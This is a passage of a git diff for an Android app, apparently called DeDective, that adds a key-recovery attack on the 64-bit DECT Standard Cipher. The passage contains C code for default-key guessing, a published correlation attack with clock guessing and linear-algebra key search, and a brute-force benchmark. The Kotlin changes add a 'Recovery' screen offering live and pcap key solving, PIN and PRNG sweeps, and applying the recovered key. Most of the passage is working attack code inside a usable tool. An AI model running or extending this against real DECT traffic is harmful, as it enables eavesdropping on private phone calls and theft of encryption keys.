++    int max_clk  = base_clk + JRC_FULL_LEN - 1;
++
++    /* 1. Precompute LLR weights w = log(Pr / (1 - Pr)) for all (l, i, j, k) */
++    float *all_tri = (float *)calloc((size_t)JRC_FULL_LEN * JRC_FULL_LEN * JRC_FULL_LEN * 64u, sizeof(float));
++    if (!all_tri) return false;
++
++    double (*w_lut)[JRC_FULL_LEN][JRC_FULL_LEN][JRC_FULL_LEN] =
++        (double (*)[JRC_FULL_LEN][JRC_FULL_LEN][JRC_FULL_LEN])calloc(JRC_EVAL_BITS, sizeof(*w_lut));
++    if (!w_lut) { free(all_tri); return false; }
++
++    for (int l = 1; l < JRC_EVAL_BITS; l++) {
++        for (int i = 0; i < JRC_FULL_LEN; i++) {
++            for (int j = 0; j < JRC_FULL_LEN; j++) {
++                for (int k = 0; k < JRC_FULL_LEN; k++) {
++                    double pr = dsc_solver_jrc_eqn_prob(l, base_clk + i, base_clk + j, base_clk + k, is_b);
++                    if (pr > 0.50001) {
++                        w_lut[l][i][j][k] = log(pr / (1.0 - pr));
++                    }
++                }
++            }
++        }
++    }
++
++    /* 2. Accumulate 64-entry score table for each of the 12^3 = 1728 clock triplets */
++    #pragma omp parallel
++    {
++        float *local_tri = (float *)calloc((size_t)JRC_FULL_LEN * JRC_FULL_LEN * JRC_FULL_LEN * 64u, sizeof(float));
++        if (local_tri) {
++            #pragma omp for schedule(static)
++            for (size_t s = 0; s < sample_count; s++) {
++                uint8_t iv_s6[3][NUM_WIN];
++                compute_iv_states(samples[s].iv, base_clk, max_clk, iv_s6);
++
++                uint8_t prev_bit = 0;
++                for (int b = 0; b < JRC_EVAL_BITS; b++) {
++                    uint8_t z = (samples[s].keystream[b / 8] >> (7 - (b & 7))) & 1u;
++                    if (b > 0) {
++                        for (int i = 0; i < JRC_FULL_LEN; i++) {
++                            for (int j = 0; j < JRC_FULL_LEN; j++) {
++                                for (int k = 0; k < JRC_FULL_LEN; k++) {
++                                    double w = w_lut[b][i][j][k];
++                                    if (w <= 0.0) continue;
++                                    size_t t_idx = (((size_t)i * JRC_FULL_LEN + (size_t)j) * JRC_FULL_LEN + (size_t)k) * 64u;
++                                    uint8_t iv6 = (uint8_t)(iv_s6[0][i] | (iv_s6[1][j] << 2) | (iv_s6[2][k] << 4));
++                                    float fw = (float)w;
++                                    for (uint32_t k6 = 0; k6 < 64; k6++) {
++                                        if (combine_fn(k6 ^ iv6, prev_bit) == z) {
++                                            local_tri[t_idx + k6] += fw;
++                                        }
++                                    }
++                                }
++                            }
++                        }
++                    }
++                    prev_bit = z;
++                }
++            }
++            #pragma omp critical
++            {
++                size_t total_f = (size_t)JRC_FULL_LEN * JRC_FULL_LEN * JRC_FULL_LEN * 64u;
++                for (size_t idx = 0; idx < total_f; idx++) all_tri[idx] += local_tri[idx];
++            }
++            free(local_tri);
++        }
++    }
++    free(w_lut);
++
++    /* 3. Evaluate all 4096 states in each of the 4 non-overlapping 3-clock sub-ranges */
++    jrc_cand_t (*sub_top)[JRC_NT] = (jrc_cand_t (*)[JRC_NT])calloc(JRC_SUBRANGES, sizeof(*sub_top));
++    jrc_cand_t *sub_all = (jrc_cand_t *)malloc(JRC_SUB_STATES * sizeof(jrc_cand_t));
++    if (!sub_top || !sub_all) {
++        free(all_tri); free(sub_top); free(sub_all);
++        return false;
++    }
++
++    for (int sr = 0; sr < JRC_SUBRANGES; sr++) {
++        int off = sr * JRC_SUB_LEN;
++        for (uint32_t st = 0; st < JRC_SUB_STATES; st++) {
++            uint16_t r0 = (uint16_t)((st >> 0) & 0x0Fu);
++            uint16_t r1 = (uint16_t)((st >> 4) & 0x0Fu);
++            uint16_t r2 = (uint16_t)((st >> 8) & 0x0Fu);
++            double sc = 0.0;
++            for (int di = 0; di < JRC_SUB_LEN; di++) {
++                uint32_t b0 = (r0 >> di) & 3u;
++                for (int dj = 0; dj < JRC_SUB_LEN; dj++) {
++                    uint32_t b1 = (r1 >> dj) & 3u;
++                    for (int dk = 0; dk < JRC_SUB_LEN; dk++) {
++                        uint32_t b2 = (r2 >> dk) & 3u;
++                        uint32_t k6 = b0 | (b1 << 2) | (b2 << 4);
++                        size_t t_idx = (((size_t)(off + di) * JRC_FULL_LEN + (size_t)(off + dj)) * JRC_FULL_LEN + (size_t)(off + dk)) * 64u;
++                        sc += (double)all_tri[t_idx + k6];
++                    }
++                }
++            }
++            sub_all[st].reg[0] = r0;
++            sub_all[st].reg[1] = r1;
++            sub_all[st].reg[2] = r2;
++            sub_all[st].score  = sc;
++        }
++        qsort(sub_all, JRC_SUB_STATES, sizeof(jrc_cand_t), cmp_jrc_cand_desc);
++        memcpy(sub_top[sr], sub_all, JRC_NT * sizeof(jrc_cand_t));
++    }
++    free(sub_all);
++
++    /* 4. Merge sub-ranges via cartesian product + cross-range equations */
++    jrc_cand_t merged[JRC_NR];
++    size_t merged_cnt = JRC_NR;
++    for (size_t i = 0; i < JRC_NR; i++) merged[i] = sub_top[0][i];
++
++    size_t max_joint = (size_t)JRC_NT * JRC_NT;
++    jrc_cand_t *joint = (jrc_cand_t *)malloc(max_joint * sizeof(jrc_cand_t));
++    if (!joint) {
++        free(all_tri); free(sub_top);
++        return false;
++    }
++
++    for (int sr = 1; sr < JRC_SUBRANGES; sr++) {
++        int seam = sr * JRC_SUB_LEN;
++        int end_clk = seam + JRC_SUB_LEN;
++        size_t left_cnt = (sr == 1) ? JRC_NT : merged_cnt;
++        const jrc_cand_t *left_arr = (sr == 1) ? sub_top[0] : merged;
++        size_t j_cnt = 0;
++
++        for (size_t a = 0; a < left_cnt; a++) {
++            for (size_t b = 0; b < JRC_NT; b++) {
++                /* Enforce consistency on the 3 shared boundary bits at clock = seam */
++                if (((left_arr[a].reg[0] >> seam) & 1u) != (sub_top[sr][b].reg[0] & 1u) ||
++                    ((left_arr[a].reg[1] >> seam) & 1u) != (sub_top[sr][b].reg[1] & 1u) ||
++                    ((left_arr[a].reg[2] >> seam) & 1u) != (sub_top[sr][b].reg[2] & 1u)) {
++                    continue;
++                }
++                jrc_cand_t cand;
++                for (int r = 0; r < 3; r++) {
++                    cand.reg[r] = (uint16_t)(left_arr[a].reg[r] | (sub_top[sr][b].reg[r] << seam));
++                }
++                double sc = left_arr[a].score + sub_top[sr][b].score;
++
++                /* Add cross-range triplets spanning [0..seam-1] and [seam..end_clk-1] */
++                for (int i = 0; i < end_clk; i++) {
++                    uint32_t b0 = (cand.reg[0] >> i) & 3u;
++                    for (int j = 0; j < end_clk; j++) {
++                        uint32_t b1 = (cand.reg[1] >> j) & 3u;
++                        for (int k = 0; k < end_clk; k++) {
++                            bool in_new = (i >= seam) || (j >= seam) || (k >= seam);
++                            bool in_old = (i < seam)  || (j < seam)  || (k < seam);
++                            if (!(in_new && in_old)) continue;
++                            uint32_t b2 = (cand.reg[2] >> k) & 3u;
++                            uint32_t k6 = b0 | (b1 << 2) | (b2 << 4);
++                            size_t t_idx = (((size_t)i * JRC_FULL_LEN + (size_t)j) * JRC_FULL_LEN + (size_t)k) * 64u;
++                            sc += (double)all_tri[t_idx + k6];
++                        }
++                    }
++                }
++                cand.score = sc;
++                joint[j_cnt++] = cand;
++            }
++        }
++        qsort(joint, j_cnt, sizeof(jrc_cand_t), cmp_jrc_cand_desc);
++        merged_cnt = (j_cnt < JRC_NR) ? j_cnt : JRC_NR;
++        if (merged_cnt == 0) break;
++        memcpy(merged, joint, merged_cnt * sizeof(jrc_cand_t));
++    }
++
++    free(joint);
++    free(sub_top);
++    free(all_tri);
++
++    /* 5. Sequential search over top-K candidates, discarding 2 edge bits per register (33 eqs -> <= 2^31) */
++    size_t verify_count = (sample_count < 4) ? sample_count : 4;
++    size_t try_k = (merged_cnt < JRC_TOP_K) ? merged_cnt : JRC_TOP_K;
++
++    for (size_t c = 0; c < try_k; c++) {
++        uint64_t pivot_row[KEY_BITS];
++        uint8_t  pivot_rhs[KEY_BITS];
++        memset(pivot_row, 0, sizeof(pivot_row));
++        memset(pivot_rhs, 0, sizeof(pivot_rhs));
++
++        for (int r = 0; r < 3; r++) {
++            for (int bit = 1; bit <= JRC_FULL_LEN - 1; bit++) { /* 11 inner bits: 1..11 -> 33 equations */
++                int clk = base_clk + bit;
++                uint64_t eq_mask = g_key_map[r][clk][0];
++                uint8_t  rhs     = (uint8_t)((merged[c].reg[r] >> bit) & 1u);
++                add_equation_gf2(pivot_row, pivot_rhs, eq_mask, rhs);
++            }
++        }
++
++        int free_cols[KEY_BITS];
++        int num_free = 0;
++        for (int col = 0; col < KEY_BITS; col++) {
++            if (pivot_row[col] == 0ULL) free_cols[num_free++] = col;
++        }
++        if (num_free <= 33) {
++            if (search_nullspace(pivot_row, pivot_rhs, free_cols, num_free,
++                                 samples, verify_count, ck_out)) {
++                return true;
++            }
++        }
++    }
++    return false;
++}
++
++static bool recover_key_typed(const dsc_ks_sample_t *samples,
++                              size_t sample_count,
++                              uint8_t ck_out[DSC_KEY_BYTES]) {
++    if (jrc_recover_key(samples, sample_count, ck_out)) {
++        return true;
++    }
++    bool is_b_silence = (samples[0].type == DSC_SAMPLE_B_SILENCE);
++    int  min_clk = is_b_silence ? 204 : 102;
++    int  max_clk = min_clk + NUM_WIN - 1;
++    size_t bit_offset = is_b_silence ? (DSC_AFIELD_TAIL_BYTES * 8u) : 0u;
++
++    /* 42,875 clock combinations x 64 possible 6-bit combiner states */
++    const size_t NUM_COMBS = (size_t)NUM_WIN * NUM_WIN * NUM_WIN;
++    float *scores = (float *)calloc(NUM_COMBS * 64u, sizeof(float));
++    if (!scores) return false;
++
++    for (size_t s = 0; s < sample_count; s++) {
++        uint8_t iv_s6[3][NUM_WIN];
++        compute_iv_states(samples[s].iv, min_clk, max_clk, iv_s6);
++
++        int eval_bits = (samples[s].type == DSC_SAMPLE_C_CHANNEL) ? MAX_EVAL_BITS : 16;
++        uint8_t prev_bit = 0;
++        for (int b = 0; b < eval_bits; b++) {
++            uint8_t z = (samples[s].keystream[b / 8] >> (7 - (b & 7))) & 1u;
++            if (b > 0) {
++                float llr = 0.05f; /* Positive log-likelihood increment for matching combiner */
++                for (int i = 0; i < NUM_WIN; i++) {
++                    for (int j = 0; j < NUM_WIN; j++) {
++                        for (int k = 0; k < NUM_WIN; k++) {
++                            size_t comb_idx = ((size_t)i * NUM_WIN + (size_t)j) * NUM_WIN + (size_t)k;
++                            uint8_t iv6 = (uint8_t)(iv_s6[0][i] | (iv_s6[1][j] << 2) | (iv_s6[2][k] << 4));
++                            for (uint32_t k6 = 0; k6 < 64; k6++) {
++                                if (combine_fn(k6 ^ iv6, prev_bit) == z) {
++                                    scores[comb_idx * 64u + k6] += llr;
++                                }
++                            }
++                        }
++                    }
++                }
++            }
++            prev_bit = z;
++        }
++        (void)bit_offset;
++    }
++
++    /* Collapse top entries into weighted votes on 108 state variables */
++    double var_vote0[STATE_VARS];
++    double var_vote1[STATE_VARS];
++    memset(var_vote0, 0, sizeof(var_vote0));
++    memset(var_vote1, 0, sizeof(var_vote1));
++
++    for (size_t c = 0; c < NUM_COMBS; c++) {
++        int i = (int)(c / (NUM_WIN * NUM_WIN));
++        int j = (int)((c / NUM_WIN) % NUM_WIN);
++        int k = (int)(c % NUM_WIN);
++
++        float best = -1e9f;
++        uint32_t best_k6 = 0;
++        for (uint32_t k6 = 0; k6 < 64; k6++) {
++            float sc = scores[c * 64u + k6];
++            if (sc > best) { best = sc; best_k6 = k6; }
++        }
++        double w = (best > 0.0f) ? (double)best : 0.0;
++        int vars[6] = { i, i + 1, 36 + j, 36 + j + 1, 72 + k, 72 + k + 1 };
++        for (int v = 0; v < 6; v++) {
++            int idx = vars[v];
++            if (idx < STATE_VARS) {
++                if ((best_k6 >> v) & 1u) var_vote1[idx] += w;
++                else                     var_vote0[idx] += w;
++            }
++        }
++    }
++    free(scores);
++
++    /* Sort 108 variables by confidence */
++    typedef struct { int var_idx; double conf; uint8_t bit; } var_rank_t;
++    var_rank_t ranked[STATE_VARS];
++    for (int v = 0; v < STATE_VARS; v++) {
++        ranked[v].var_idx = v;
++        if (var_vote1[v] >= var_vote0[v]) {
++            ranked[v].bit  = 1;
++            ranked[v].conf = var_vote1[v] - var_vote0[v];
++        } else {
++            ranked[v].bit  = 0;
++            ranked[v].conf = var_vote0[v] - var_vote1[v];
++        }
++    }
++    for (int a = 0; a < STATE_VARS - 1; a++) {
++        for (int b = a + 1; b < STATE_VARS; b++) {
++            if (ranked[b].conf > ranked[a].conf) {
++                var_rank_t tmp = ranked[a];
++                ranked[a] = ranked[b];
++                ranked[b] = tmp;
++            }
++        }
++    }
++
++    /* Key-Ranking (thesis-webview.pdf Sec. 7.6):
++     * Collect up to 34 linearly independent equations sorted by |s_x| confidence.
++     * Search 2^30 nullspace first, then flip up to 8 weakest RHS bits (1-bit flips)
++     * before falling back to the 30-equation (2^34) NTW search. */
++    uint64_t sel_mask[34];
++    uint8_t  sel_rhs[34];
++    int      sel_count = 0;
++
++    uint64_t pivot_row[KEY_BITS];
++    uint8_t  pivot_rhs[KEY_BITS];
++    memset(pivot_row, 0, sizeof(pivot_row));
++    memset(pivot_rhs, 0, sizeof(pivot_rhs));
++
++    for (int v = 0; v < STATE_VARS && sel_count < 34; v++) {
++        int var_idx = ranked[v].var_idx;
++        int reg = var_idx / 36;
++        int off = var_idx % 36;
++        if (reg >= 3 || off >= 36) continue;
++        int clk = min_clk + off;
++        uint64_t eq_mask = g_key_map[reg][clk][0];
++        if (add_equation_gf2(pivot_row, pivot_rhs, eq_mask, ranked[v].bit)) {
++            sel_mask[sel_count] = eq_mask;
++            sel_rhs[sel_count]  = ranked[v].bit;
++            sel_count++;
++        }
++    }
++
++    size_t verify_count = (sample_count < 4) ? sample_count : 4;
++    int free_cols[KEY_BITS];
++    int num_free = 0;
++
++    if (sel_count >= 34) {
++        /* Try ranked 34-equation system (2^30) + 1-bit flips of weakest 8 equations */
++        int max_flips = (sel_count > 8) ? 8 : sel_count;
++        for (int flip = -1; flip < max_flips; flip++) {
++            memset(pivot_row, 0, sizeof(pivot_row));
++            memset(pivot_rhs, 0, sizeof(pivot_rhs));
++            for (int e = 0; e < sel_count; e++) {
++                uint8_t rhs = sel_rhs[e];
++                if (flip >= 0 && e == (sel_count - 1 - flip)) rhs ^= 1u;
++                add_equation_gf2(pivot_row, pivot_rhs, sel_mask[e], rhs);
++            }
++            num_free = 0;
++            for (int col = 0; col < KEY_BITS; col++) {
++                if (pivot_row[col] == 0ULL) free_cols[num_free++] = col;
++            }
++            if (search_nullspace(pivot_row, pivot_rhs, free_cols, num_free,
++                                 samples, verify_count, ck_out)) {
++                return true;
++            }
++        }
++    }
++
++    /* Fallback: classic TARGET_RANK (30) equations -> 2^34 nullspace */
++    int base_n = (sel_count < TARGET_RANK) ? sel_count : TARGET_RANK;
++    memset(pivot_row, 0, sizeof(pivot_row));
++    memset(pivot_rhs, 0, sizeof(pivot_rhs));
++    for (int e = 0; e < base_n; e++) {
++        add_equation_gf2(pivot_row, pivot_rhs, sel_mask[e], sel_rhs[e]);
++    }
++    num_free = 0;
++    for (int col = 0; col < KEY_BITS; col++) {
++        if (pivot_row[col] == 0ULL) free_cols[num_free++] = col;
++    }
++return search_nullspace(pivot_row, pivot_rhs, free_cols, num_free,
++                        samples, verify_count, ck_out);
++}
++
++bool dsc_solver_recover_key(const dsc_ks_sample_t *samples,
++                            size_t sample_count,
++                            uint8_t ck_out[DSC_KEY_BYTES]) {
++    if (!samples || sample_count == 0 || !ck_out) return false;
++    if (dsc_solver_try_default_keys(samples, sample_count, ck_out, NULL)) {
++        return true;
++    }
++    init_key_maps();
++
++    size_t c_cnt = 0, b_cnt = 0;
++    for (size_t i = 0; i < sample_count; i++) {
++        if (samples[i].type == DSC_SAMPLE_C_CHANNEL) c_cnt++;
++        else                                       b_cnt++;
++    }
++
++    if (c_cnt == 0 || b_cnt == 0) {
++        return recover_key_typed(samples, sample_count, ck_out);
++    }
++
++    uint8_t chosen_type = (c_cnt >= 1000 || c_cnt >= b_cnt)
++                          ? (uint8_t)DSC_SAMPLE_C_CHANNEL
++                          : (uint8_t)DSC_SAMPLE_B_SILENCE;
++    size_t chosen_cnt = (chosen_type == DSC_SAMPLE_C_CHANNEL) ? c_cnt : b_cnt;
++    dsc_ks_sample_t *filtered = (dsc_ks_sample_t *)malloc(chosen_cnt * sizeof(dsc_ks_sample_t));
++    if (!filtered) return recover_key_typed(samples, sample_count, ck_out);
++
++    size_t idx = 0;
++    for (size_t i = 0; i < sample_count; i++) {
++        if (samples[i].type == chosen_type) filtered[idx++] = samples[i];
++    }
++    bool ok = recover_key_typed(filtered, idx, ck_out);
++    free(filtered);
++    return ok;
++}
++
++size_t dsc_solver_load_samples(const char *ks_path,
++                               dsc_ks_sample_t **out_samples) {
++    if (!ks_path || !out_samples) return 0;
++    *out_samples = NULL;
++    FILE *fp = fopen(ks_path, "rb");
++    if (!fp) return 0;
++
++    fseek(fp, 0, SEEK_END);
++    long fsz = ftell(fp);
++    fseek(fp, 0, SEEK_SET);
++    if (fsz <= 0) { fclose(fp); return 0; }
++
++    size_t count = (size_t)fsz / sizeof(dsc_ks_sample_t);
++    if (count == 0) { fclose(fp); return 0; }
++
++    dsc_ks_sample_t *buf = (dsc_ks_sample_t *)malloc(count * sizeof(dsc_ks_sample_t));
++    if (!buf) { fclose(fp); return 0; }
++
++    size_t rd = fread(buf, sizeof(dsc_ks_sample_t), count, fp);
++    fclose(fp);
++    *out_samples = buf;
++    return rd;
++}
++
++static double solver_wall_sec(void) {
++#ifdef _OPENMP
++    return omp_get_wtime();
++#else
++    struct timespec ts;
++#if defined(__ANDROID__) || !defined(TIME_UTC)
++    clock_gettime(CLOCK_MONOTONIC, &ts);
++#else
++    timespec_get(&ts, TIME_UTC);
++#endif
++    return (double)ts.tv_sec + (double)ts.tv_nsec * 1e-9;
++#endif
++}
++
++bool dsc_solver_benchmark(uint64_t num_keys,
++                          double *elapsed_sec_out,
++                          double *keys_per_sec_out) {
++    if (num_keys < 64ULL) num_keys = 64ULL;
++    uint64_t batches = (num_keys + 63ULL) / 64ULL;
++    uint64_t total_tested = batches * 64ULL;
++
++    static const uint64_t lane_pat[6] = {
++        0xAAAAAAAAAAAAAAAAULL, 0xCCCCCCCCCCCCCCCCULL, 0xF0F0F0F0F0F0F0F0ULL,
++        0xFF00FF00FF00FF00ULL, 0xFFFF0000FFFF0000ULL, 0xFFFFFFFF00000000ULL
++    };
++
++    uint64_t sink = 0ULL;
++    double t0 = solver_wall_sec();
++
++    #pragma omp parallel for schedule(static) reduction(^:sink)
++    for (uint64_t idx = 0; idx < batches; idx++) {
++        uint64_t key_slice[KEY_BITS];
++        for (int d = 0; d < 6; d++) key_slice[d] = lane_pat[d];
++        for (int d = 6; d < KEY_BITS; d++) {
++            key_slice[d] = (((idx >> (d - 6)) & 1ULL) != 0ULL) ? ~0ULL : 0ULL;
++        }
++
++        uint64_t r1[R1_LEN], r2[R2_LEN], r3[R3_LEN], r4[R4_LEN];
++        memset(r1, 0, sizeof(r1));
++        memset(r2, 0, sizeof(r2));
++        memset(r3, 0, sizeof(r3));
++        memset(r4, 0, sizeof(r4));
++
++        for (int k = 0; k < KEY_BITS; k++) {
++            uint64_t kb = key_slice[k];
++            bs_clock_r1(r1, kb);
++            bs_clock_r2(r2, kb);
++            bs_clock_r3(r3, kb);
++            bs_clock_r4(r4, kb);
++        }
++
++        uint64_t comb = 0ULL;
++        uint64_t mismatch = 0ULL;
++        for (size_t i = 0; i < 48u; i++) {
++            if (i == 11u) {
++                uint64_t z1 = 0, z2 = 0, z3 = 0, z4 = 0;
++                for (int b = 0; b < R1_LEN; b++) z1 |= r1[b];
++                for (int b = 0; b < R2_LEN; b++) z2 |= r2[b];
++                for (int b = 0; b < R3_LEN; b++) z3 |= r3[b];
++                for (int b = 0; b < R4_LEN; b++) z4 |= r4[b];
++                r1[R1_LEN - 1] ^= ~z1;
++                r2[R2_LEN - 1] ^= ~z2;
++                r3[R3_LEN - 1] ^= ~z3;
++                r4[R4_LEN - 1] ^= ~z4;
++            }
++            comb = bs_combine(comb, r1, r2, r3);
++            if (i >= 40u) {
++                mismatch |= comb;
++            }
++            if (i + 1u < 48u) {
++                uint64_t c1 = r2[9] ^ r3[10] ^ r4[0];
++                uint64_t c2 = r1[8] ^ r3[10] ^ r4[1];
++                uint64_t c3 = r1[8] ^ r2[9]  ^ r4[2];
++                BS_CLOCK_IRREG(R1_LEN, bs_clock_r1, r1, c1);
++                BS_CLOCK_IRREG(R2_LEN, bs_clock_r2, r2, c2);
++                BS_CLOCK_IRREG(R3_LEN, bs_clock_r3, r3, c3);
++                bs_clock_r4(r4, 0ULL);
++                bs_clock_r4(r4, 0ULL);
++                bs_clock_r4(r4, 0ULL);
++            }
++        }
++        sink ^= mismatch;
++    }
++
++    double dt = solver_wall_sec() - t0;
++    if (dt < 1e-6) dt = 1e-6;
++    (void)sink;
++    if (elapsed_sec_out)  *elapsed_sec_out  = dt;
++    if (keys_per_sec_out) *keys_per_sec_out = (double)total_tested / dt;
++    return true;
++}
+diff --git a/android_new/android/app/src/main/cpp/dsc_solver.h b/android/app/src/main/cpp/dsc_solver.h
+new file mode 100644
+index 0000000..093a415
+--- /dev/null
++++ b/android/app/src/main/cpp/dsc_solver.h
+@@ -0,0 +1,54 @@
++#ifndef DSC_SOLVER_H
++#define DSC_SOLVER_H
++
++#include "dsc_cipher.h"
++#include "dsc_collector.h"
++#include <stdint.h>
++#include <stddef.h>
++#include <stdbool.h>
++
++#ifdef __cplusplus
++extern "C" {
++#endif
++
++/* Verify a single 64-bit CK candidate against collected keystream samples. */
++bool dsc_solver_verify_key(const uint8_t ck[DSC_KEY_BYTES],
++                           const dsc_ks_sample_t *samples,
++                           size_t sample_count);
++
++/* Fast pre-check against common default / factory / test 64-bit CK patterns.
++ * Returns true and writes the matching key to ck_out (and optional label to name_out). */
++bool dsc_solver_try_default_keys(const dsc_ks_sample_t *samples,
++                                 size_t sample_count,
++                                 uint8_t ck_out[DSC_KEY_BYTES],
++                                 const char **name_out);
++
++/* Compute the JRC-2015 (Coisel & Sanchez Martin) equation verification
++ * probability p1 + 0.5625 * p2 + 0.5 * p3 for output bit l (1..8)
++ * and register clock triplet (t1, t2, t3). */
++double dsc_solver_jrc_eqn_prob(int l, int t1, int t2, int t3, bool is_bfield);
++
++/* Recover 64-bit CK from collected keystream samples.
++ * Runs default-key pre-check first, then JRC-2015 sub-range/joint-table
++ * clock-guessing (33 equations -> <= 2^31 keys, sequential top-k list)
++ * with NTW/Key-Ranking fallback + 64-bit bit-sliced nullspace search.
++ * Returns true if a key matching the verification samples was found. */
++bool dsc_solver_recover_key(const dsc_ks_sample_t *samples,
++                            size_t sample_count,
++                            uint8_t ck_out[DSC_KEY_BYTES]);
++
++/* Load keystream samples from a binary file written by dsc_collector. */
++size_t dsc_solver_load_samples(const char *ks_path,
++                               dsc_ks_sample_t **out_samples);
++
++/* Benchmark the 64-bit bit-sliced DSC key-testing throughput (keys/sec)
++ * over at least num_keys candidate keys (rounded up to multiples of 64). */
++bool dsc_solver_benchmark(uint64_t num_keys,
++                          double *elapsed_sec_out,
++                          double *keys_per_sec_out);
++
++#ifdef __cplusplus
++}
++#endif
++
++#endif /* DSC_SOLVER_H */
+diff --git a/android/app/src/main/java/com/dedective/app/MainActivity.kt b/android/app/src/main/java/com/dedective/app/MainActivity.kt
+index 4084d26..2eb6ad6 100644
+--- a/android/app/src/main/java/com/dedective/app/MainActivity.kt
++++ b/android/app/src/main/java/com/dedective/app/MainActivity.kt
+@@ -29,8 +29,10 @@ import androidx.compose.foundation.layout.widthIn
+ import androidx.compose.material.icons.Icons
+ import androidx.compose.material.icons.filled.GraphicEq
+ import androidx.compose.material.icons.filled.Radio
++import androidx.compose.material.icons.filled.Key
+ import androidx.compose.material.icons.filled.Settings
+ import androidx.compose.material.icons.outlined.GraphicEq
++import androidx.compose.material.icons.outlined.Key
+ import androidx.compose.material.icons.outlined.Radio
+ import androidx.compose.material.icons.outlined.Settings
+ import androidx.compose.material3.ExperimentalMaterial3Api
+@@ -66,6 +68,7 @@ import com.dedective.app.ui.AppTab
+ import com.dedective.app.ui.DeDectiveViewModel
+ import com.dedective.app.ui.components.LegalDisclaimerDialog
+ import com.dedective.app.ui.screens.ChannelScreen
++import com.dedective.app.ui.screens.RecoveryScreen
+ import com.dedective.app.ui.screens.ScannerScreen
+ import com.dedective.app.ui.screens.SettingsScreen
+ import com.dedective.app.ui.theme.DeDectiveTheme
+@@ -88,16 +91,18 @@ class MainActivity : ComponentActivity() {
+ 
+ private data class NavItem(
+     val tab: AppTab,
+-    val labelRes: Int,
++    val labelRes: Int?,
++    val labelText: String?,
+     val selectedIcon: ImageVector,
+     val unselectedIcon: ImageVector,
+     val tag: String
+ )
+ 
+ private val navItems = listOf(
+-    NavItem(AppTab.SCANNER, R.string.tab_scanner, Icons.Filled.GraphicEq, Icons.Outlined.GraphicEq, "nav_scanner"),
+-    NavItem(AppTab.CHANNEL, R.string.tab_channel, Icons.Filled.Radio, Icons.Outlined.Radio, "nav_channel"),
+-    NavItem(AppTab.SETTINGS, R.string.tab_settings, Icons.Filled.Settings, Icons.Outlined.Settings, "nav_settings")
++    NavItem(AppTab.SCANNER, R.string.tab_scanner, null, Icons.Filled.GraphicEq, Icons.Outlined.GraphicEq, "nav_scanner"),
++    NavItem(AppTab.CHANNEL, R.string.tab_channel, null, Icons.Filled.Radio, Icons.Outlined.Radio, "nav_channel"),
++    NavItem(AppTab.RECOVERY, null, "Recovery", Icons.Filled.Key, Icons.Outlined.Key, "nav_recovery"),
++    NavItem(AppTab.SETTINGS, R.string.tab_settings, null, Icons.Filled.Settings, Icons.Outlined.Settings, "nav_settings")
+ )
+ 
+ @OptIn(ExperimentalMaterial3Api::class)
+@@ -125,6 +130,14 @@ private fun DeDectiveApp(
+         }
+     }
+ 
++    val ksPickerLauncher = rememberLauncherForActivityResult(
++        contract = ActivityResultContracts.OpenDocument()
++    ) { uri ->
++        if (uri != null) {
++            viewModel.runDscSolveFromKsUri(uri)
++        }
++    }
++
+     DisposableEffect(context) {
+         val receiver = object : BroadcastReceiver() {
+             override fun onReceive(ctx: Context?, intent: Intent?) {
+@@ -232,12 +245,13 @@ private fun DeDectiveApp(
+                                 selected = selected,
+                                 onClick = { viewModel.selectTab(item.tab) },
+                                 icon = {
++                                    val lbl = item.labelText ?: stringResource(item.labelRes!!)
+                                     Icon(
+                                         imageVector = if (selected) item.selectedIcon else item.unselectedIcon,
+-                                        contentDescription = stringResource(item.labelRes)
++                                        contentDescription = lbl
+                                     )
+                                 },
+-                                label = { Text(stringResource(item.labelRes)) },
++                                label = { Text(item.labelText ?: stringResource(item.labelRes!!)) },
+                                 colors = NavigationBarItemDefaults.colors(
+                                     selectedIconColor = RfColors.Cyan,
+                                     selectedTextColor = RfColors.Cyan,
+@@ -265,12 +279,13 @@ private fun DeDectiveApp(
+                                 selected = selected,
+                                 onClick = { viewModel.selectTab(item.tab) },
+                                 icon = {
++                                    val lbl = item.labelText ?: stringResource(item.labelRes!!)
+                                     Icon(
+                                         imageVector = if (selected) item.selectedIcon else item.unselectedIcon,
+-                                        contentDescription = stringResource(item.labelRes)
++                                        contentDescription = lbl
+                                     )
+                                 },
+-                                label = { Text(stringResource(item.labelRes)) },
++                                label = { Text(item.labelText ?: stringResource(item.labelRes!!)) },
+                                 colors = NavigationRailItemDefaults.colors(
+                                     selectedIconColor = RfColors.Cyan,
+                                     selectedTextColor = RfColors.Cyan,
+@@ -315,6 +330,28 @@ private fun DeDectiveApp(
+                         modifier = contentModifier
+                     )
+ 
++                    AppTab.RECOVERY -> RecoveryScreen(
++                        state = state,
++                        onSolveFromLive = viewModel::runDscSolveFromLive,
++                        onClearLiveKs = viewModel::clearLiveKsBuffer,
++                        onLoadKsFile = { ksPickerLauncher.launch(arrayOf("*/*")) },
++                        onSolveFromCapturePcap = viewModel::runDscSolveFromCapturePcap,
++                        onUpdateRsPair = viewModel::updateRecoveryRsPair,
++                        onUpdateRsAuth = viewModel::updateRecoveryRsAuth,
++                        onUpdateRandF = viewModel::updateRecoveryRandF,
++                        onUpdateRes1 = viewModel::updateRecoveryRes1,
++                        onUpdatePinOrAc = viewModel::updateRecoveryPinOrAc,
++                        onUpdatePinStart = viewModel::updateRecoveryPinStart,
++                        onUpdatePinEnd = viewModel::updateRecoveryPinEnd,
++                        onRunPinSweep = viewModel::runPinSweep,
++                        onRunPrngSweep = viewModel::runPrngSweep,
++                        onRunComboSweep = viewModel::runComboSweep,
++                        onRunBenchmark = viewModel::runCryptoBenchmark,
++                        onApplyRecoveredKey = viewModel::applyRecoveredKey,
++                        onCancelRecovery = viewModel::cancelRecoveryTask,
++                        modifier = contentModifier
++                    )
++
+                     AppTab.SETTINGS -> SettingsScreen(
+                         state = state,
+                         onRefreshUsb = viewModel::refreshUsbDevices,
+diff --git a/android/app/src/main/java/com/dedective/app/core/DectPacketReceiver.kt b/android/app/src/main/java/com/dedective/app/core/DectPacketReceiver.kt
+index 1bdf7fa..b3b33ac 100644
+--- a/android/app/src/main/java/com/dedective/app/core/DectPacketReceiver.kt
++++ b/android/app/src/main/java/com/dedective/app/core/DectPacketReceiver.kt
+@@ -12,6 +12,13 @@ package com.dedective.app.core
+  * - Known-key DSC (64-bit) & DSC2 (128-bit Annex M) decryption with Unprotected/Single/Multi B-field formats
+  * - Passive Security Audit (Security Level 0..3, Cleartext CC, Late Encryption, IV-Reuse)
+  */
++data class DsaaAuthEvent(
++    val rsPairHex: String? = null,
++    val rsAuthHex: String? = null,
++    val randFHex: String? = null,
++    val res1Hex: String? = null
++)
++
+ data class DecodedLivePacket(
+     val isPp: Boolean,
